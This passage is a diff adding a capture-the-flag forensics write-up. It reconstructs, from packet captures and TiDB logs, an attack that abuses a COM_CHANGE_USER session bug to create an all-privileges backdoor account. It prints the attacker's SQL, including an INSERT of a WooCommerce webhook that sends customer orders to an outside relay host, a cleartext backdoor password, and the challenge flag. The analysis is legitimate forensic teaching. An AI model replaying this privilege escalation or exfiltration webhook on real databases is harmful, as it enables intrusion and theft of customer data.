+<span class="w">  </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>ip.dst<span class="w"> </span>-e<span class="w"> </span>mysql.command<span class="w"> </span>-e<span class="w"> </span>mysql.thread_id<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-e<span class="w"> </span>mysql.user<span class="w"> </span>-e<span class="w"> </span>mysql.schema<span class="w"> </span>-e<span class="w"> </span>mysql.query<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-e<span class="w"> </span>mysql.response_code<span class="w"> </span>-e<span class="w"> </span>mysql.error_code<span class="w"> </span>-e<span class="w"> </span>mysql.error.message</code></pre></div>
+<p>The server greeting contains the MySQL <strong>Thread ID</strong>, which is the TiDB connection ID (<code>mysql.thread_id</code>). That is what links a <code>[conn=NNNN]</code> entry in <code>tidb.log</code> to a TCP stream in the pcap. For 2100668:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;mysql.server_greeting&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>ip.dst<span class="w"> </span>-e<span class="w"> </span>mysql.thread_id<span class="w"> </span><span class="p">|</span><span class="w"> </span>grep<span class="w"> </span><span class="m">2100668</span></code></pre></div>
+<p>Result:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>175285  2026-12-16T18:06:02.597097Z  1554  10.84.22.11  3306  10.84.17.43  32787  2100668</code></pre></div>
+<p>Connection 2100668 is TCP stream 1554, coming from <code>10.84.17.43</code>. I also note that the source is not an administration service address (<code>10.84.22.x</code>) but a customer container.</p>
+<h2 id="en-a-failed-com_change_user-and-a-session-gone-sideways">A failed COM_CHANGE_USER, and a session gone sideways</h2>
+<p>Filtering MySQL <code>COM_CHANGE_USER</code> commands (command 17) targeting nonexistent <code>nx_*</code> accounts yields exactly four attempts, all from <code>10.84.17.43</code>:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;mysql.command==17 &amp;&amp; mysql.user contains &quot;nx_&quot;&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>mysql.user</code></pre></div>
+<p>Output:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>689   17:55:41.643  nx_c472711c22e32479
+1072  18:00:22.165  nx_9fc744be602abd68
+1205  18:01:53.372  nx_cba67bd13590e29e
+1554  18:06:02.598  nx_f51200a450364e18</code></pre></div>
+<p>These four streams correspond respectively to TiDB connections <code>2098938</code>, <code>2099704</code>, <code>2099970</code> and <code>2100668</code>. Looking more closely at stream 1554, the one that creates <code>wc_cache_sync</code>:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;tcp.stream==1554 &amp;&amp; (mysql.command || mysql.login_request || mysql.server_greeting || mysql.response_code || mysql.error_code)&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>ip.src<span class="w"> </span>-e<span class="w"> </span>mysql.command<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-e<span class="w"> </span>mysql.user<span class="w"> </span>-e<span class="w"> </span>mysql.schema<span class="w"> </span>-e<span class="w"> </span>mysql.query<span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-e<span class="w"> </span>mysql.response_code<span class="w"> </span>-e<span class="w"> </span>mysql.error_code<span class="w"> </span>-e<span class="w"> </span>mysql.error.message</code></pre></div>
+<p>I get the following sequence:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>175287 18:06:02.597245  login_request  user=su_2598 schema=sdb_2598
+175289 18:06:02.598      response 0x00 (OK)
+175290 18:06:02.598749  cmd=17 (COM_CHANGE_USER) user=nx_f51200a450364e18 schema=sdb_2598
+175291 18:06:02.604498      response 0xff / errno 1045
+        Access denied for user &#39;nx_f51200a450364e18&#39;@&#39;10.84.17.43&#39;
+175292 18:06:02.605165  cmd=3  CREATE USER &#39;wc_cache_sync&#39;@&#39;%&#39; IDENTIFIED BY &#39;Ch-UUD6w36k6tb6UyrvIB4MF&#39;
+175293 18:06:02.617286      response 0x00 (OK)
+175294 18:06:02.617852  cmd=3  GRANT ALL PRIVILEGES ON *.* TO &#39;wc_cache_sync&#39;@&#39;%&#39; WITH GRANT OPTION
+175295 18:06:02.630457      response 0x00 (OK)
+175296 18:06:02.630922  cmd=3  SELECT User, Host, plugin FROM mysql.user WHERE User = &#39;wc_cache_sync&#39;
+175297 18:06:02.632843      response (rows)</code></pre></div>
+<p>The connection first authenticated with the credentials of the <code>corvanestudio.test</code> site: <code>su_2598</code> on schema <code>sdb_2598</code>. Right after that, a <code>COM_CHANGE_USER</code> to a nonexistent user fails (<code>Access denied</code>, errno 1045). Then, <strong>on the same connection</strong>, <code>CREATE USER</code> and <code>GRANT ALL ON *.*</code> succeed without issue.</p>
+<p>Principal <code>wc_cache_sync</code> now holds every global privilege, with <code>GRANT OPTION</code>. Its password is visible in clear text in the query (<code>Ch-UUD6w36k6tb6UyrvIB4MF</code>, which should be treated as compromised). Almost immediately, a new stream (stream 1555, frame 175307) logs in as <code>wc_cache_sync</code> and runs <code>SELECT CURRENT_USER()</code>, confirming the account is operational.</p>
+<h2 id="en-why-a-failed-authentication-hands-over-every-privilege">Why a failed authentication hands over every privilege</h2>
+<p>In MySQL, <code>COM_CHANGE_USER</code> lets a client switch users on an existing connection. In affected TiDB versions, the connection handler changes the current user and closes/replaces the session context <strong>before</strong> authentication completes. When authentication of the new user fails (here, because the <code>nx_*</code> account does not exist), TiDB does return error 1045 to the client, but it does not restore the previous session state. The connection is left in an inconsistent state: the user context is empty, which is exactly what the <code>[user=]</code> field in <code>tidb.log</code> reflects, and subsequent privilege checks are bypassed.</p>
+<p>There is even a direct trace of the malfunction on the first attempt: after a rejected <code>COM_CHANGE_USER</code>, <code>SELECT CURRENT_USER()</code> fails with <code>[err=..."Missing session variable when eval builtin"]</code> (frames 70994/70995, connection 2098938). The user session variables are simply no longer initialized.</p>
+<p>The upstream fix appears in the <strong>public TiDB 8.5.8 release notes</strong> (August 27, 2026):</p>
+<blockquote>
+<p>Fix the issue that <code>COM_CHANGE_USER</code> authentication failure might leave the
+connection in an inconsistent session state <strong>#69691</strong> @ bb7133</p>
+</blockquote>
+<p>The PR fixes the issue by saving the previous user, database, authentication plugin and context before <code>COM_CHANGE_USER</code>, and restoring them if an authentication step fails. The defect has no CVE; the issue number listed in the public release notes is <strong>69691</strong>. This is the fourth answer requested by the brief.</p>
+<h2 id="en-four-attempts-one-first-out-of-privilege-query">Four attempts, one first out-of-privilege query</h2>
+<p>The four streams do not all behave the same way. For each one, I look at what happens before and after the rejected <code>COM_CHANGE_USER</code>:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th style="text-align: right;">Stream</th>
+<th style="text-align: right;">Conn ID</th>
+<th>UTC time</th>
+<th>Initial user</th>
+<th>What happens</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: right;">689</td>
+<td style="text-align: right;">2098938</td>
+<td>17:55:41</td>
+<td><code>su_2598</code> / <code>sdb_2598</code></td>
+<td><code>SET GLOBAL max_allowed_packet</code> → <strong>denied</strong> 1227; <code>COM_CHANGE_USER nx_c472...</code> → denied 1045; <code>SELECT CURRENT_USER()</code> → error 1105. First attempt, no out-of-privilege action succeeded.</td>
+</tr>
+<tr>
+<td style="text-align: right;">1072</td>
+<td style="text-align: right;"><strong>2099704</strong></td>
+<td>18:00:22</td>
+<td><code>su_2598</code> / <code>sdb_2598</code></td>
+<td><code>SET GLOBAL</code> → denied 1227; <code>COM_CHANGE_USER nx_9fc7...</code> → denied 1045; <strong><code>SET GLOBAL max_allowed_packet = 67108864</code> → OK</strong>. First successful execution of a forbidden query.</td>
+</tr>
+<tr>
+<td style="text-align: right;">1205</td>
+<td style="text-align: right;">2099970</td>
+<td>18:01:53</td>
+<td><code>su_2598</code> / <code>sdb_2598</code></td>
+<td><code>CREATE USER IF NOT EXISTS 'su_2598'@'%'</code> and <code>GRANT USAGE ON *.*</code> first denied (1227 / 8121); after the rejected <code>COM_CHANGE_USER nx_cba6...</code>, the same two statements <strong>succeed</strong> (frames 134736-134739).</td>
+</tr>
+<tr>
+<td style="text-align: right;">1554</td>
+<td style="text-align: right;">2100668</td>
+<td>18:06:02</td>
+<td><code>su_2598</code> / <code>sdb_2598</code></td>
+<td><code>COM_CHANGE_USER nx_f512...</code> denied; <strong><code>CREATE USER 'wc_cache_sync'@'%'</code> + <code>GRANT ALL PRIVILEGES ON *.* ... WITH GRANT OPTION</code> → OK</strong>.</td>
+</tr>
+</tbody>
+</table></div>
+<p>Stream 1072 is the one that answers the &ldquo;First exercise of excess privilege&rdquo; finding:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>118812 18:00:22.161993  login_request user=su_2598 schema=sdb_2598
+118814 18:00:22.162598  OK
+118815 18:00:22.163023  SELECT @@GLOBAL.max_allowed_packet
+118817 18:00:22.164830  SET GLOBAL max_allowed_packet = 67108864
+118818 18:00:22.165362  ERR 1227 Access denied; you need SUPER or SYSTEM_VARIABLES_ADMIN
+118819 18:00:22.165905  COM_CHANGE_USER user=nx_9fc744be602abd68 schema=sdb_2598
+118820 18:00:22.166193  ERR 1045 Access denied for user &#39;nx_9fc744be602abd68&#39;@&#39;10.84.17.43&#39;
+118821 18:00:22.166583  SET GLOBAL max_allowed_packet = 67108864
+118822 18:00:22.172867  OK</code></pre></div>
+<p>The server log confirms the execution:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[2026/12/16 18:00:22.165 +00:00] [WARN] ... Access denied; you need (at least one of) the SUPER or SYSTEM_VARIABLES_ADMIN privilege(s) ...
+[2026/12/16 18:00:22.166 +00:00] [INFO] ... [&quot;Change User&quot;] ... user:nx_9fc744be602abd68 ... err=&quot;[server:1045]Access denied ...&quot;
+[2026/12/16 18:00:22.172 +00:00] [INFO] [set.go:170] [&quot;set global var&quot;] [conn=2099704] [name=max_allowed_packet] [val=67108864]</code></pre></div>
+<p>Stream 689 (17:55:41) had tried the same thing, but the <code>SET GLOBAL</code> was denied and no out-of-privilege query succeeded afterwards. The first <strong>effective exercise</strong> of the excess privilege is therefore connection <strong>2099704</strong> (stream 1072), at <code>18:00:22.172867 UTC</code>.</p>
+<p>Be careful not to confuse this <code>SET GLOBAL</code> with those from the legitimate service <code>svc_tunables@10.84.22.55</code>, which reapplies global variables every 10 minutes (for example connection 2099550 at 17:59:28 or 2101274 at 18:09:28, both from <code>10.84.22.55</code>). Connection 2099704 comes from <code>10.84.17.43</code>, a customer container, and follows a failed <code>COM_CHANGE_USER</code>.</p>
+<h2 id="en-who-is-behind-su_2598">Who is behind su_2598?</h2>
+<p>Connection 2099704 authenticates as <code>su_2598</code>. In <code>evidence/inventory/sites.csv</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>st-5c3a4a,C-739904,Corvane Studio,corvanestudio.test,basic,sites-node-06,su_2598,sdb_2598,active,2022-09-14
+st-f131e9,C-739904,Corvane Studio,corvanestudioportfolio.test,basic,sites-node-08,su_2469,sdb_2469,active,2024-06-18</code></pre></div>
+<p><code>su_2598</code> belongs to site <code>st-5c3a4a</code> (<code>corvanestudio.test</code>) of customer <strong>C-739904</strong> (Corvane Studio). That customer also owns the second site <code>st-f131e9</code> (<code>corvanestudioportfolio.test</code>).</p>
+<p>The nginx logs confirm the internal mapping: loopback <code>/wp-cron.php</code> requests originating from <code>10.84.17.43</code> carry Host <code>corvanestudio.test</code> (node <code>sites-node-06</code>), while those from <code>10.84.17.90</code> carry Host <code>corvanestudioportfolio.test</code> (node <code>sites-node-08</code>):</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>grep<span class="w"> </span>-h<span class="w"> </span><span class="s1">&#39;^10\.84\.17\.43 &#39;</span><span class="w"> </span>evidence/web-edge/sites-node-06-nginx-access.log<span class="w"> </span><span class="p">|</span><span class="w"> </span>head<span class="w"> </span>-1
+<span class="c1"># 10.84.17.43 ... &quot;POST /wp-cron.php...&quot; ... &quot;https://corvanestudio.test&quot;</span>
+grep<span class="w"> </span>-h<span class="w"> </span><span class="s1">&#39;^10\.84\.17\.90 &#39;</span><span class="w"> </span>evidence/web-edge/sites-node-08-nginx-access.log<span class="w"> </span><span class="p">|</span><span class="w"> </span>head<span class="w"> </span>-1
+<span class="c1"># 10.84.17.90 ... &quot;POST /wp-cron.php...&quot; ... &quot;https://corvanestudioportfolio.test&quot;</span></code></pre></div>
+<p>Now, how did the PHP code get introduced? The external address <code>198.51.100.73</code> appears only on Corvane Studio&rsquo;s two sites. On the first site, <code>corvanestudio.test</code>:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>17:54:13 GET  /wp-login.php                                      200
+17:54:23 POST /wp-login.php                                      302  (admin login succeeded)
+17:54:45 POST /wp-admin/update.php?action=upload-plugin          200
+17:54:48 GET  /wp-admin/plugins.php?action=activate&amp;plugin=perf-cache-tools%2Fperf-cache-tools.php
+17:55:35 GET  /wp-admin/admin.php?page=pct-tools                 200
+17:55:41 POST /wp-json/pct/v1/diag                               500  (1st attempt, stream 689)
+18:00:15 GET  /wp-admin/admin.php?page=pct-tools                 200
+18:00:22 POST /wp-json/pct/v1/diag                               200  (stream 1072)
+18:01:45 GET  /wp-admin/admin.php?page=pct-tools                 200
+18:01:53 POST /wp-json/pct/v1/diag?scope=account                 200  (stream 1205)
+18:05:55 GET  /wp-admin/admin.php?page=pct-tools                 200
+18:06:02 POST /wp-json/pct/v1/sync                               200  (stream 1554)</code></pre></div>
+<p>The same user <code>198.51.100.73</code> then does the same thing on the second site, <code>corvanestudioportfolio.test</code>, starting at 18:09:13: admin login, upload and activation of the same <code>perf-cache-tools</code> plugin, followed by calls to <code>/wp-json/pct/v1/sync?op=inventory</code> (18:10:42), <code>?op=apply</code> (18:17:09) and <code>?op=export</code> (18:24:52).</p>
+<p>Plugin <code>perf-cache-tools</code> is therefore the PHP code that, running inside the site&rsquo;s container, uses the site&rsquo;s MySQL credentials (<code>su_2598</code>) and then the newly created global account (<code>wc_cache_sync</code>) to talk to SiteDB. The customer behind all of this activity is <strong>C-739904</strong>, which gives the first answer.</p>
+<h2 id="en-what-wc_cache_sync-actually-changed">What wc_cache_sync actually changed</h2>
+<p>I now pull every connection authenticated as <code>wc_cache_sync</code>:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;mysql.login_request &amp;&amp; mysql.user==&quot;wc_cache_sync&quot;&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>tcp.stream<span class="w"> </span>-e<span class="w"> </span>ip.src</code></pre></div>
+<p>Four sessions show up:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th style="text-align: right;">Stream</th>
+<th>Time</th>
+<th>Source</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: right;">1555</td>
+<td>18:06:02</td>
+<td>10.84.17.43 (<code>corvanestudio.test</code>)</td>
+<td><code>SELECT CURRENT_USER()</code> right after creation</td>
+</tr>
+<tr>
+<td style="text-align: right;">1966</td>
+<td>18:10:42</td>
+<td>10.84.17.90 (<code>corvanestudioportfolio.test</code>)</td>
+<td>inventory: <code>information_schema.TABLES</code> + order counts across 12 <code>sdb_*</code> schemas</td>
+</tr>
+<tr>
+<td style="text-align: right;">2507</td>
+<td>18:17:09</td>
+<td>10.84.17.90</td>
+<td>reads <code>sdb_2456</code>, then <strong>writes</strong></td>
+</tr>
+<tr>
+<td style="text-align: right;">3145</td>
+<td>18:24:42</td>
+<td>10.84.17.90</td>
+<td>reads/exfiltrates orders and PII from <code>sdb_2652</code> and <code>sdb_3124</code></td>
+</tr>
+</tbody>
+</table></div>
+<p>Stream 2507 is the only one performing writes. I extract its queries:</p>
+<div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>tshark<span class="w"> </span>-r<span class="w"> </span>...<span class="w"> </span>-Y<span class="w"> </span><span class="s1">&#39;tcp.stream==2507 &amp;&amp; mysql.query&#39;</span><span class="w"> </span><span class="se">\</span>
+<span class="w">  </span>-T<span class="w"> </span>fields<span class="w"> </span>-e<span class="w"> </span>frame.number<span class="w"> </span>-e<span class="w"> </span>frame.time_utc<span class="w"> </span>-e<span class="w"> </span>mysql.query</code></pre></div>
+<p>Notably, I find:</p>
+<div class="code-block" data-lang="sql"><div class="code-head"><span class="code-lang">sql</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="c1">-- 293411  18:17:09.808</span>
+<span class="k">SELECT</span><span class="w"> </span><span class="n">option_value</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_options</span>
+<span class="k">WHERE</span><span class="w"> </span><span class="n">option_name</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">&#39;woocommerce_tillpoint_settings&#39;</span><span class="p">;</span>
+
+<span class="c1">-- 293413</span>
+<span class="k">SELECT</span><span class="w"> </span><span class="n">u</span><span class="p">.</span><span class="n">ID</span><span class="p">,</span><span class="w"> </span><span class="n">u</span><span class="p">.</span><span class="n">user_login</span><span class="p">,</span><span class="w"> </span><span class="n">u</span><span class="p">.</span><span class="n">user_email</span>
+<span class="k">FROM</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_users</span><span class="w"> </span><span class="n">u</span>
+<span class="k">INNER</span><span class="w"> </span><span class="k">JOIN</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_usermeta</span><span class="w"> </span><span class="n">m</span>
+<span class="w">  </span><span class="k">ON</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="n">user_id</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">u</span><span class="p">.</span><span class="n">ID</span><span class="w"> </span><span class="k">AND</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="n">meta_key</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">&#39;wp_capabilities&#39;</span>
+<span class="k">WHERE</span><span class="w"> </span><span class="n">m</span><span class="p">.</span><span class="n">meta_value</span><span class="w"> </span><span class="k">LIKE</span><span class="w"> </span><span class="s1">&#39;%administrator%&#39;</span><span class="p">;</span>
+
+<span class="c1">-- 293415</span>
+<span class="k">SELECT</span><span class="w"> </span><span class="n">webhook_id</span><span class="p">,</span><span class="w"> </span><span class="n">status</span><span class="p">,</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">topic</span><span class="p">,</span><span class="w"> </span><span class="n">delivery_url</span>
+<span class="k">FROM</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_wc_webhooks</span><span class="p">;</span>
+
+<span class="c1">-- 293417  18:17:09.816292  (next frame = OK)</span>
+<span class="k">INSERT</span><span class="w"> </span><span class="k">INTO</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_wc_webhooks</span>
+<span class="w">  </span><span class="p">(</span><span class="n">status</span><span class="p">,</span><span class="w"> </span><span class="n">name</span><span class="p">,</span><span class="w"> </span><span class="n">user_id</span><span class="p">,</span><span class="w"> </span><span class="n">delivery_url</span><span class="p">,</span><span class="w"> </span><span class="n">secret</span><span class="p">,</span><span class="w"> </span><span class="n">topic</span><span class="p">,</span>
+<span class="w">   </span><span class="n">date_created</span><span class="p">,</span><span class="w"> </span><span class="n">date_created_gmt</span><span class="p">,</span><span class="w"> </span><span class="n">date_modified</span><span class="p">,</span><span class="w"> </span><span class="n">date_modified_gmt</span><span class="p">,</span>
+<span class="w">   </span><span class="n">api_version</span><span class="p">,</span><span class="w"> </span><span class="n">failure_count</span><span class="p">,</span><span class="w"> </span><span class="n">pending_delivery</span><span class="p">)</span>
+<span class="k">VALUES</span>
+<span class="w">  </span><span class="p">(</span><span class="s1">&#39;active&#39;</span><span class="p">,</span><span class="w"> </span><span class="s1">&#39;Order sync&#39;</span><span class="p">,</span><span class="w"> </span><span class="mi">1</span><span class="p">,</span>
+<span class="w">   </span><span class="s1">&#39;https://hooks.paynotify-relay.test/v2/n/4427abc384cf65985a9d&#39;</span><span class="p">,</span>
+<span class="w">   </span><span class="s1">&#39;HsKp4UzouA8p4KHY7JDSAPUlv6XyPW62&#39;</span><span class="p">,</span>
+<span class="w">   </span><span class="s1">&#39;order.created&#39;</span><span class="p">,</span><span class="w"> </span><span class="n">NOW</span><span class="p">(),</span><span class="w"> </span><span class="n">UTC_TIMESTAMP</span><span class="p">(),</span><span class="w"> </span><span class="n">NOW</span><span class="p">(),</span><span class="w"> </span><span class="n">UTC_TIMESTAMP</span><span class="p">(),</span>
+<span class="w">   </span><span class="mi">3</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">-- 293419  18:17:09.820286</span>
+<span class="k">DELETE</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_options</span>
+<span class="k">WHERE</span><span class="w"> </span><span class="n">option_name</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">&#39;_transient_woocommerce_webhook_ids_status_active&#39;</span><span class="p">;</span>
+
+<span class="c1">-- 293421</span>
+<span class="k">SELECT</span><span class="w"> </span><span class="n">webhook_id</span><span class="p">,</span><span class="w"> </span><span class="n">status</span><span class="p">,</span><span class="w"> </span><span class="n">topic</span><span class="p">,</span><span class="w"> </span><span class="n">delivery_url</span>
+<span class="k">FROM</span><span class="w"> </span><span class="n">sdb_2456</span><span class="p">.</span><span class="n">wp_wc_webhooks</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">status</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">&#39;active&#39;</span><span class="p">;</span></code></pre></div>
+<p>This is a persistent modification of the WooCommerce configuration of schema <code>sdb_2456</code>: an active &ldquo;Order sync&rdquo; webhook pointing at <code>hooks.paynotify-relay.test</code> to exfiltrate orders (<code>order.created</code>), along with a shared secret, and deletion of the matching cache transient so WooCommerce sees the webhook immediately.</p>
+<p>The <code>sites.csv</code> inventory maps <code>sdb_2456</code> to:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>st-ac73d0,C-417374,Marrowby Outfitters,marrowbyoutfitters.test,commerce,sites-node-07,su_2456,sdb_2456,active,2022-03-01</code></pre></div>
+<p>The altered site is therefore <strong><code>st-ac73d0</code></strong> (Marrowby Outfitters, customer C-417374). The matching HTTP action is <code>POST /wp-json/pct/v1/sync?op=apply</code> on <code>corvanestudioportfolio.test</code> at 18:17:09 (200), which lines up perfectly with the pcap and <code>tidb.log</code>.</p>
+<p>Streams 1966 and 3145 also show read-only reconnaissance and exfiltration:</p>
 <ul>
-<li><code>challenges/forensics/tidb-ayayay/solve.py</code> : reproduit l&rsquo;analyse avec
-  <code>tshark</code> et <code>csv</code>, vérifie le premier flux hors privilèges, le client, le
-  site altéré et imprime le flag.</li>
-<li><code>challenges/forensics/tidb-ayayay/notes.md</code> : table de correspondance des
-  preuves (flux, connection IDs, frames, logs, schémas).</li>
+<li>1966 (18:10:42): order counts for 12 commerce schemas (<code>sdb_2456</code>, <code>sdb_2652</code>, <code>sdb_2997</code>, <code>sdb_3124</code>, <code>sdb_3833</code>, <code>sdb_3949</code>, <code>sdb_4249</code>, <code>sdb_4419</code>, <code>sdb_4455</code>, <code>sdb_4472</code>, <code>sdb_4516</code>, <code>sdb_4739</code>);</li>
+<li>3145 (18:24:42): reads the last 500 orders and billing details from <code>sdb_2652</code> (site <code>st-dbf7af</code>, Whitlow Cartography) and <code>sdb_3124</code> (site <code>st-8d2640</code>, Hollins Physio), plus the <code>woocommerce_tillpoint_settings</code> options.</li>
 </ul>
+<p>Those reads do not modify configuration; the site whose stored configuration was modified remains <code>st-ac73d0</code>.</p>
+<h2 id="en-the-four-answers-and-the-flag">The four answers and the flag</h2>
+<p>Putting the evidence together:</p>
+<div class="table-wrap"><table>
+<thead>
+<tr>
+<th style="text-align: right;">#</th>
+<th>Finding</th>
+<th>Value</th>
+<th>Main evidence</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: right;">1</td>
+<td>Responsible customer</td>
+<td><strong>C-739904</strong></td>
+<td><code>sites.csv</code>: <code>su_2598</code> -&gt; <code>st-5c3a4a</code> <code>corvanestudio.test</code>; nginx logs: <code>10.84.17.43</code> -&gt; <code>corvanestudio.test</code>; admin upload of <code>perf-cache-tools</code> by <code>198.51.100.73</code></td>
+</tr>
+<tr>
+<td style="text-align: right;">2</td>
+<td>First out-of-privilege execution</td>
+<td><strong>2099704</strong></td>
+<td>stream 1072; frames 118819/118820 rejected <code>COM_CHANGE_USER</code>, then frames 118821/118822 accepted <code>SET GLOBAL max_allowed_packet = 67108864</code>; <code>tidb.log</code> 18:00:22.172 <code>set global var conn=2099704</code></td>
+</tr>
+<tr>
+<td style="text-align: right;">3</td>
+<td>Altered site</td>
+<td><strong>st-ac73d0</strong></td>
+<td>stream 2507; frames 293417 (<code>INSERT INTO sdb_2456.wp_wc_webhooks</code>) and 293419 (<code>DELETE FROM sdb_2456.wp_options</code>); <code>sdb_2456</code> -&gt; <code>st-ac73d0</code> Marrowby Outfitters</td>
+</tr>
+<tr>
+<td style="text-align: right;">4</td>
+<td>Root cause (TiDB issue)</td>
+<td><strong>69691</strong></td>
+<td>TiDB 8.5.8 release notes: &ldquo;Fix the issue that <code>COM_CHANGE_USER</code> authentication failure might leave the connection in an inconsistent session state #69691&rdquo;; seen in the <code>[user=]</code> log entries and rejected <code>COM_CHANGE_USER</code> commands followed by accepted global queries</td>
+</tr>
+</tbody>
+</table></div>
+<p>Hence the flag:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{C-739904_2099704_st-ac73d0_69691}</code></pre></div>
+<h2 id="en-the-script-that-replays-the-analysis">The script that replays the analysis</h2>
+<p>The script <code>challenges/forensics/tidb-ayayay/solve.py</code> automates this chain with <code>tshark</code> and <code>csv</code>: it finds suspicious <code>COM_CHANGE_USER</code> commands to <code>nx_*</code>, isolates the first accepted privileged query, resolves the customer owning <code>su_2598</code>, follows the <code>wc_cache_sync</code> connections down to the writes in <code>sdb_2456</code>, and prints the flag. It takes the directory containing <code>evidence/</code> as an argument (defaulting to <code>extracted/</code> if it exists). The file <code>challenges/forensics/tidb-ayayay/notes.md</code> also documents the evidence cross-reference table: streams, connection IDs, frames, logs and schemas.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Solveur « tidb ayayay » (forensics, id 85).</span>
+
+<span class="sd">Chaîne d&#39;attribution :</span>
